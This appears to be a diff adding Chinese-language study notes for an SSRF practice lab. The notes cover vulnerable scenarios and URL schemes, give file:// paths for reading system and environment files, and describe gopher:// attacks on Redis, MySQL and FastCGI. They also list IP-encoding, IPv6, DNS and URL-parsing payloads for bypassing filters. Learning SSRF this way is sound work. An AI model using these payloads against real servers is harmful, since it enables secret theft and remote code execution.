@@ -1,0 +1,79 @@
+https://github.com/TaoLjx/SSRF#%E5%BF%AB%E9%80%9F%E5%BC%80%E5%A7%8B
+1、无过滤（GET）(POST Body)
+可直接输入内网网址访问
+2、隐藏参数注入（页面没有显示 URL 输入框。但服务端接受 'callback' 和 'redirect_uri' 参数）
+3、Webhook测试（支付/集成 Webhook 测试：开发者使用此工具向自己的回调 URL 发送模拟事件，验证 Webhook 处理逻辑是否正确。）
+只发POST，如果是目标只接受GET不行
+4、协议级SSRF
+
+环境	支持
+Python requests	只有 http/https
+Python urllib	http/https/ftp/file（没有 gopher）
+curl	基本全支持（看编译选项，--proto 还能限制）
+PHP allow_url_fopen=On	http/https/ftp/file/phar
+PHP + curl 扩展	加 gopher/dict
+Java URL	http/https/ftp/file/jar/netdoc
+Go / Node 常见 HTTP 客户端	通常只有 http/https
+
+（1）File协议，文件导入/内容抓取功能：应用接受任意 URL 并获取内容，未对协议类型做限制，导致攻击者可以用 file:// 协议直接读取服务器本地文件。
+file:///etc/passwd
+file:///c:/windows/win.ini
+file:///proc/self/environ          ← 环境变量，常含密钥
+file:///proc/self/cmdline
+（2）gopher://	发任意 TCP 字节流 → 打 Redis/MySQL/FPM/SMTP
+gopher://<host>:<port>/_<经过 URL 编码的原始字节>
+
+服务      端口     目标
+MySQL	3306	在未设密码时，可导出数据库，甚至向系统写入恶意文件。
+FastCGI	9000	攻击 PHP-FPM，在条件满足时可实现 RCE。
+Redis	6379	覆盖系统文件（如写入 Webshell 或 SSH 公钥），或获取反向 Shell。
+Memcached	11211	利用存储数据的反序列化漏洞（PHP/Python/Ruby）来触发 RCE。
+PostgreSQL	5432	在未设密码时，可导出数据库或写入恶意文件。
+Zabbix	10050	在 EnableRemoteCommands=1 时，可执行 Shell 命令。
+SMTP	25	以受害者身份向任意目标发送邮件。
+
+
+
+（3）dict://	端口探测、Redis 简单命令
+    端口扫描器，也是打 Redis 的轻量替代（dict://host:6379/info 能直接拿到 Redis 信息页）。
+
+（4）ftp://	匿名 FTP、历史 FTP bounce
+（5）ldap://	打内网 LDAP、外带数据
+（6）tftp://	UDP 服务
+（7）jar:// / netdoc://	Java 特有，读 jar 内文件 / 读文件
+（8）phar://	PHP 特有，触发反序列化
+
+5、IP绕过
+（1）同一 IP 的不同写法
+写法	   为什么等于 127.0.0.1
+127.1	  inet_aton 允许省略中间段，补 0
+127.0.1	  同上
+2130706433	 十进制整数（0x7F000001）
+0x7f000001	 十六进制
+0177.0.0.1	 八进制
+127.0.0.1.	 末尾带点，DNS 仍解析
+127.０.０.１	全角数字，某些解析器会转换
+0.0.0.0	     在 Linux 上连本机
+
+（2）IPv6
+http://[::1]/
+http://[::ffff:127.0.0.1]/
+http://[0:0:0:0:0:ffff:127.0.0.1]/
+http://[::ffff:7f00:1]/
+
+（3）DNS 层面
+http://127.0.0.1.nip.io/
+http://10.0.0.1.sslip.io/
+http://localtest.me:8081/
+http://169.254.x.x.nip.io:8081/
+
+（4）URL 解析差异
+@ 的陷阱
+http://expected.com@127.0.0.1/
+# 的陷阱
+http://127.0.0.1#@expected.com/
+反斜杠
+http://expected.com\@127.0.0.1/
+编码
+http://127.0.0.%31/          ← %31 = 1
+http://%31%32%37.0.0.1/                       校验在解码前做
